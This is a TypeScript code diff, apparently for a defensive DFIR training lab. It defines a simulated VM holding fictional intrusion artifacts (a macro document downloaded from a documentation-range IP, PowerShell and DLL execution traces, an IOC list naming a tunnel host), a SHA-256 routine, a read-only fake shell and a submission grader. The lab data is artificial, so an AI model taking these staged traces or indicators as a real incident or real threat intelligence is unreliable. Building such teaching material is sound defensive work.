+      'ScheduledTask \\Microsoft\\Windows\\Defrag\\ScheduledDefrag (legitimate)',
+      'Prefetch POWERSHELL.EXE last run 2027-01-02 09:03 run count 3',
+      'ShimCache upd.dll executed flag set, modified 2027-01-02 09:04',
+    ].join('\n') + '\n',
+  },
+  {
+    path: '/cases/artifacts/browser.txt',
+    content: [
+      'Download invoice.docm from http://198.51.100.77/invoice.docm at 2027-01-02 09:01',
+      'Visit https://docs.example.org/policy at 2027-01-02 08:40',
+    ].join('\n') + '\n',
+  },
+  { path: '/cases/iocs.txt', content: '198.51.100.77\n203.0.113.77\ntunnel.example.net\nupd.dll\ninvoice.docm\n' },
+]
+
+function resolvePath(cwd: string, target: string): string {
+  const raw = target.startsWith('/') ? target : `${cwd}/${target}`
+  const parts: string[] = []
+  for (const p of raw.split('/')) {
+    if (!p || p === '.') continue
+    if (p === '..') parts.pop()
+    else parts.push(p)
+  }
+  return '/' + parts.join('/')
+}
+
+const dirsOf = () => {
+  const dirs = new Set<string>(['/'])
+  for (const f of VM_FILES) {
+    const parts = f.path.split('/').filter(Boolean)
+    for (let i = 1; i < parts.length; i++) dirs.add('/' + parts.slice(0, i).join('/'))
+  }
+  return dirs
+}
+
+/** Synchronous SHA-256 (FIPS 180-4) so sha256sum is honest. */
+export function sha256Hex(input: string): string {
+  const K = [0x428a2f98, 0x71374491, 0xb5c0fbcf, 0xe9b5dba5, 0x3956c25b, 0x59f111f1, 0x923f82a4, 0xab1c5ed5, 0xd807aa98, 0x12835b01, 0x243185be, 0x550c7dc3, 0x72be5d74, 0x80deb1fe, 0x9bdc06a7, 0xc19bf174, 0xe49b69c1, 0xefbe4786, 0x0fc19dc6, 0x240ca1cc, 0x2de92c6f, 0x4a7484aa, 0x5cb0a9dc, 0x76f988da, 0x983e5152, 0xa831c66d, 0xb00327c8, 0xbf597fc7, 0xc6e00bf3, 0xd5a79147, 0x06ca6351, 0x14292967, 0x27b70a85, 0x2e1b2138, 0x4d2c6dfc, 0x53380d13, 0x650a7354, 0x766a0abb, 0x81c2c92e, 0x92722c85, 0xa2bfe8a1, 0xa81a664b, 0xc24b8b70, 0xc76c51a3, 0xd192e819, 0xd6990624, 0xf40e3585, 0x106aa070, 0x19a4c116, 0x1e376c08, 0x2748774c, 0x34b0bcb5, 0x391c0cb3, 0x4ed8aa4a, 0x5b9cca4f, 0x682e6ff3, 0x748f82ee, 0x78a5636f, 0x84c87814, 0x8cc70208, 0x90befffa, 0xa4506ceb, 0xbef9a3f7, 0xc67178f2]
+  const bytes = new TextEncoder().encode(input)
+  const bitLen = bytes.length * 8
+  const padded = new Uint8Array((((bytes.length + 9 + 63) >> 6) << 6))
+  padded.set(bytes)
+  padded[bytes.length] = 0x80
+  const dv = new DataView(padded.buffer)
+  dv.setUint32(padded.length - 4, bitLen >>> 0)
+  dv.setUint32(padded.length - 8, Math.floor(bitLen / 2 ** 32))
+  let h = [0x6a09e667, 0xbb67ae85, 0x3c6ef372, 0xa54ff53a, 0x510e527f, 0x9b05688c, 0x1f83d9ab, 0x5be0cd19]
+  const w = new Uint32Array(64)
+  const rotr = (x: number, n: number) => (x >>> n) | (x << (32 - n))
+  for (let block = 0; block < padded.length; block += 64) {
+    for (let i = 0; i < 16; i++) w[i] = dv.getUint32(block + i * 4)
+    for (let i = 16; i < 64; i++) {
+      const s0 = rotr(w[i - 15], 7) ^ rotr(w[i - 15], 18) ^ (w[i - 15] >>> 3)
+      const s1 = rotr(w[i - 2], 17) ^ rotr(w[i - 2], 19) ^ (w[i - 2] >>> 10)
+      w[i] = (w[i - 16] + s0 + w[i - 7] + s1) >>> 0
+    }
+    let [a, b, c, d, e, f, g, hh] = h
+    for (let i = 0; i < 64; i++) {
+      const S1 = rotr(e, 6) ^ rotr(e, 11) ^ rotr(e, 25)
+      const ch = (e & f) ^ (~e & g)
+      const t1 = (hh + S1 + ch + K[i] + w[i]) >>> 0
+      const S0 = rotr(a, 2) ^ rotr(a, 13) ^ rotr(a, 22)
+      const maj = (a & b) ^ (a & c) ^ (b & c)
+      const t2 = (S0 + maj) >>> 0
+      hh = g; g = f; f = e; e = (d + t1) >>> 0; d = c; c = b; b = a; a = (t1 + t2) >>> 0
+    }
+    h = h.map((v, i) => (v + [a, b, c, d, e, f, g, hh][i]) >>> 0)
+  }
+  return h.map((v) => v.toString(16).padStart(8, '0')).join('')
+}
+
+export interface ShellResult { output: string; state: VmState; clear?: boolean }
+
+export function runShell(command: string, state: VmState): ShellResult {
+  const cmd = command.trim()
+  const next: VmState = { cwd: state.cwd, history: cmd ? [...state.history, cmd] : state.history }
+  if (!cmd) return { output: '', state: next }
+  const args = cmd.match(/(?:[^\s"]+|"[^"]*")+/g)?.map(stripQuotes) ?? []
+  const [bin, ...rest] = args
+  const dirs = dirsOf()
+  const fileAt = (p: string) => VM_FILES.find((f) => f.path === resolvePath(state.cwd, p))
+  switch (bin) {
+    case 'help':
+      return { output: 'Commands: ls [path] · cd <path> · pwd · cat <file> · grep [-i] <pattern> <file> · head/tail [-n N] <file> · wc -l <file> · find <path> · sha256sum <file> · whoami · hostname · history · echo · clear', state: next }
+    case 'pwd': return { output: state.cwd, state: next }
+    case 'whoami': return { output: 'analyst', state: next }
+    case 'hostname': return { output: 'blueteamdeck-lab-vm (simulated)', state: next }
+    case 'echo': return { output: rest.join(' '), state: next }
+    case 'clear': return { output: '', state: next, clear: true }
+    case 'history': return { output: next.history.map((h, i) => `${i + 1}  ${h}`).join('\n'), state: next }
+    case 'ls': {
+      const target = resolvePath(state.cwd, rest[0] ?? '.')
+      if (VM_FILES.some((f) => f.path === target)) return { output: target.split('/').pop() ?? target, state: next }
+      if (!dirs.has(target)) return { output: `ls: cannot access '${rest[0]}': No such file or directory`, state: next }
+      const prefix = target === '/' ? '/' : target + '/'
+      const names = new Set<string>()
+      for (const f of VM_FILES) if (f.path.startsWith(prefix)) names.add(f.path.slice(prefix.length).split('/')[0])
+      return { output: [...names].sort().join('  '), state: next }
+    }
+    case 'cd': {
+      const target = resolvePath(state.cwd, rest[0] ?? '/home/analyst')
+      if (!dirs.has(target)) return { output: `cd: no such file or directory: ${rest[0]}`, state: next }
+      return { output: '', state: { ...next, cwd: target } }
+    }
+    case 'cat': {
+      const f = rest[0] ? fileAt(rest[0]) : undefined
+      return { output: f ? f.content.replace(/\n$/, '') : `cat: ${rest[0] ?? ''}: No such file or directory`, state: next }
+    }
+    case 'grep': {
+      const flags = rest.filter((a) => a.startsWith('-'))
+      const [pattern, file] = rest.filter((a) => !a.startsWith('-'))
+      const f = file ? fileAt(file) : undefined
+      if (!pattern || !f) return { output: 'usage: grep [-i] <pattern> <file>', state: next }
+      const lines = f.content.split('\n').filter((l) => flags.includes('-i') ? l.toLowerCase().includes(pattern.toLowerCase()) : l.includes(pattern))
+      return { output: lines.join('\n') || '(no matches)', state: next }
+    }
+    case 'head': case 'tail': {
+      const nIdx = rest.indexOf('-n')
+      const n = nIdx >= 0 ? Number(rest[nIdx + 1]) || 10 : 10
+      const file = rest.filter((a, i) => !a.startsWith('-') && i !== nIdx + 1)[0]
+      const f = file ? fileAt(file) : undefined
+      if (!f) return { output: `${bin}: ${file ?? ''}: No such file or directory`, state: next }
+      const lines = f.content.replace(/\n$/, '').split('\n')
+      return { output: (bin === 'head' ? lines.slice(0, n) : lines.slice(-n)).join('\n'), state: next }
+    }
+    case 'wc': {
+      const file = rest.filter((a) => !a.startsWith('-'))[0]
+      const f = file ? fileAt(file) : undefined
+      if (!f) return { output: `wc: ${file ?? ''}: No such file or directory`, state: next }
+      return { output: `${f.content.split('\n').filter(Boolean).length} ${file}`, state: next }
+    }
+    case 'find': {
+      const target = resolvePath(state.cwd, rest[0] ?? '.')
+      const prefix = target === '/' ? '/' : target + '/'
+      const found = VM_FILES.filter((f) => f.path === target || f.path.startsWith(prefix)).map((f) => f.path)
+      return { output: found.join('\n') || `find: '${rest[0]}': No such file or directory`, state: next }
+    }
+    case 'sha256sum': {
+      const f = rest[0] ? fileAt(rest[0]) : undefined
+      return { output: f ? `${sha256Hex(f.content)}  ${rest[0]}` : `sha256sum: ${rest[0] ?? ''}: No such file or directory`, state: next }
+    }
+    default:
+      return { output: `${bin}: command not found in this simulated VM. Type "help".`, state: next }
+  }
+}
+
+/** Run a lab submission with the right engine. Terminal/DFIR labs
+ *  submit a command transcript (one command per line); the result
+ *  rows are the final command outputs, one row per command. */
+export function runLabTool(tool: LabTool, input: string, datasetId: string): RunResult {
+  const dataset = LAB_DATASETS[datasetId]
+  if (!dataset) return fail(`Unknown dataset ${datasetId}.`)
+  switch (tool) {
+    case 'spl': return runSpl(input, dataset)
+    case 'kql': return runKql(input, dataset)
+    case 'pcap': return runTshark(input, dataset)
+    case 'sigma': return runSigma(input, dataset)
+    case 'yara': return runYara(input, dataset)
+    case 'terminal': case 'dfir': {
+      let state: VmState = { cwd: '/home/analyst', history: [] }
+      const rows: LabRow[] = []
+      for (const line of input.split('\n').map((l) => l.trim()).filter(Boolean)) {
+        const r = runShell(line, state)
+        state = r.state
+        rows.push({ command: line, output: r.output.slice(0, 2000) })
+      }
+      if (!rows.length) return fail('No commands submitted. Run commands in the terminal first.')
+      return { ok: true, columns: ['command', 'output'], rows, summary: `${rows.length} commands executed` }
+    }
+  }
+}
